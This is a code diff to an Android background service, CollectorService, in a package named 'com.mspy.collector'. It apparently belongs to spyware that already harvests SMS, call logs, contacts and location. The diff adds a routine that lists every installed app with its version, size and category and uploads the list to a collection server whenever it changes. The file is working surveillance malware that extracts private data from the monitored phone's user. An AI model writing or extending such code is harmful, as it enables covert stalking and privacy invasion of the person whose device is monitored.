@@ -8,6 +8,9 @@ import android.content.ContentResolver;
 import android.content.Context;
 import android.content.Intent;
 import android.content.SharedPreferences;
+import android.content.pm.ApplicationInfo;
+import android.content.pm.PackageInfo;
+import android.content.pm.PackageManager;
 import android.database.Cursor;
 import android.location.Location;
 import android.location.LocationManager;
@@ -24,8 +27,10 @@ import androidx.core.app.NotificationCompat;
 import com.google.gson.JsonArray;
 import com.google.gson.JsonObject;
 import com.mspy.collector.api.ApiClient;
+import java.io.File;
 import java.nio.charset.StandardCharsets;
 import java.security.MessageDigest;
+import java.util.List;
 import java.util.Timer;
 import java.util.TimerTask;
 
@@ -37,6 +42,7 @@ public class CollectorService extends Service {
     private static final String KEY_LAST_CALL_DATE = "last_call_date";
     private static final String KEY_LAST_CONTACTS_HASH = "last_contacts_hash";
     private static final String KEY_LAST_LOCATION_TIME = "last_location_time";
+    private static final String KEY_LAST_APPS_HASH = "last_installed_apps_hash";
     private static final int MAX_SMS_BATCH = 100;
     private static final int MAX_CALLS_BATCH = 50;
 
@@ -120,6 +126,7 @@ public class CollectorService extends Service {
         collectCalls();
         collectContacts();
         collectLocation();
+        collectInstalledApps();
         Log.d(TAG, "=== COLETA FINALIZADA ===");
     }
 
@@ -361,6 +368,91 @@ public class CollectorService extends Service {
             Log.e(TAG, "Sem permissão de localização: " + e.getMessage());
         } catch (Exception e) {
             Log.e(TAG, "Erro localização: " + e.getMessage(), e);
+        }
+    }
+
+    private void collectInstalledApps() {
+        try {
+            PackageManager pm = getPackageManager();
+            List<PackageInfo> packages = pm.getInstalledPackages(0);
+            JsonArray apps = new JsonArray();
+            StringBuilder fingerprint = new StringBuilder();
+
+            for (PackageInfo pi : packages) {
+                ApplicationInfo ai = pi.applicationInfo;
+                if (ai == null) continue;
+
+                String pkg = ai.packageName != null ? ai.packageName
+                        : (pi.packageName != null ? pi.packageName : "");
+
+                String label;
+                try {
+                    CharSequence cs = pm.getApplicationLabel(ai);
+                    label = cs != null ? cs.toString() : pkg;
+                } catch (Exception e) {
+                    label = pkg;
+                }
+
+                String version = pi.versionName != null ? pi.versionName : "";
+
+                long size = 0L;
+                try {
+                    if (ai.sourceDir != null) {
+                        File apk = new File(ai.sourceDir);
+                        if (apk.exists()) size = apk.length();
+                    }
+                } catch (Exception ignored) {
+                }
+
+                JsonObject app = new JsonObject();
+                app.addProperty("name", label);
+                app.addProperty("package_name", pkg);
+                app.addProperty("version", version);
+                app.addProperty("size", size);
+                app.addProperty("category", appCategoryLabel(ai.category));
+                apps.add(app);
+
+                fingerprint.append(pkg).append('|').append(version).append(';');
+            }
+
+            if (apps.size() == 0) {
+                Log.d(TAG, "Apps: nenhum pacote visível (verificar QUERY_ALL_PACKAGES)");
+                return;
+            }
+
+            String currentHash = sha256(fingerprint.toString());
+            String lastHash = prefs.getString(KEY_LAST_APPS_HASH, "");
+            if (currentHash.equals(lastHash)) {
+                Log.d(TAG, "Apps: sem alterações (" + apps.size() + " pacotes)");
+                return;
+            }
+
+            JsonObject payload = new JsonObject();
+            payload.add("apps", apps);
+            boolean sent = apiClient.sendData("/data/installed-apps", payload);
+            Log.d(TAG, "Apps enviados: " + sent + " (" + apps.size() + " pacotes)");
+            if (sent) {
+                prefs.edit().putString(KEY_LAST_APPS_HASH, currentHash).apply();
+            } else {
+                showToast("❌ Erro ao enviar apps", Toast.LENGTH_SHORT);
+            }
+        } catch (Exception e) {
+            Log.e(TAG, "Erro apps: " + e.getMessage(), e);
+            showToast("❌ Erro apps: " + e.getMessage(), Toast.LENGTH_SHORT);
+        }
+    }
+
+    private String appCategoryLabel(int category) {
+        switch (category) {
+            case ApplicationInfo.CATEGORY_GAME: return "game";
+            case ApplicationInfo.CATEGORY_AUDIO: return "audio";
+            case ApplicationInfo.CATEGORY_VIDEO: return "video";
+            case ApplicationInfo.CATEGORY_IMAGE: return "image";
+            case ApplicationInfo.CATEGORY_SOCIAL: return "social";
+            case ApplicationInfo.CATEGORY_NEWS: return "news";
+            case ApplicationInfo.CATEGORY_MAPS: return "maps";
+            case ApplicationInfo.CATEGORY_PRODUCTIVITY: return "productivity";
+            default: return "other";
         }
     }
 
